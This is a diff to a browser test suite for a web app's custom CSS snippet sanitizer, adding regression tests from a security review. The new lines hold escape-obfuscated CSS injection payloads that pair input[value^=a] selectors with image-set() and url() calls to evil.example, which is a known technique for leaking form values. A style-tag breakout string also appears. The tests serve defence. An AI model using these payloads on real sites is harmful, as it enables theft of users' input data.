@@ -304,6 +304,10 @@ const noHScroll = ev => ev(() => document.documentElement.scrollWidth <= documen
     await p.reload(); await ready(p); await p.waitForFunction(() => !!document.getElementById("zkx-css"), null, { timeout: 8000 });
     ok(await ev(() => getComputedStyle(document.body).backgroundColor === "rgb(9, 9, 9)"), "snippets apply again after a reload (kept on this device)");
     ok(await ev(() => document.head.lastElementChild.id === "zkx-css" && /<\/style|@import/i.test(ZKX.cleanCss("a{}</style><script>x</script>@import 'x';")) === false), "the snippets come after the theme styles; </style> and @import cannot break out");
+    // security review v80: every escape is decoded before matching (image\-set( spelled with a non-hex escape)
+    const vec = await ev(() => [String.raw`input[value^=a]{background:image\-set("https://evil.example/a" 1x)}`, String.raw`b{background:-webkit-image\-set("https://evil.example/b" 1x)}`, String.raw`c{background:\69 mage-set("https://evil.example/c" 1x)}`, String.raw`d{background:u\rl(https://evil.example/d)}`, String.raw`e{background:image\2d set("https://evil.example/e" 1x)}`].map(x => ZKX.cleanCss(x)));
+    ok(vec.every(c => c != null && !/image-set\(|url\(https/i.test(c.replace(/\\/g, "").replace(/69 /g, "i").replace(/2d /g, "-"))), "escaped image-set( / -webkit-image-set( / url( are caught: " + JSON.stringify(vec));
+    ok(await ev(() => ZKX.cleanCss(String.raw`a::before{content:"\201C\"x\""}`) === String.raw`a::before{content:"“\"x\""}`), "escaped quotes inside strings stay escaped (the snippet keeps its meaning)");
     await go("settings/appearance");
     await p.fill(".zkx-cssta", "} body { display: none } .a {"); await p.press(".zkx-cssta", "Tab"); await wait(300);
     ok(await ev(() => document.getElementById("zkx-css").textContent === "" && /Unbalanced/.test(document.querySelector(".zkx-snip").innerText)), "unbalanced braces (an escape from the scope) refuse the snippet");
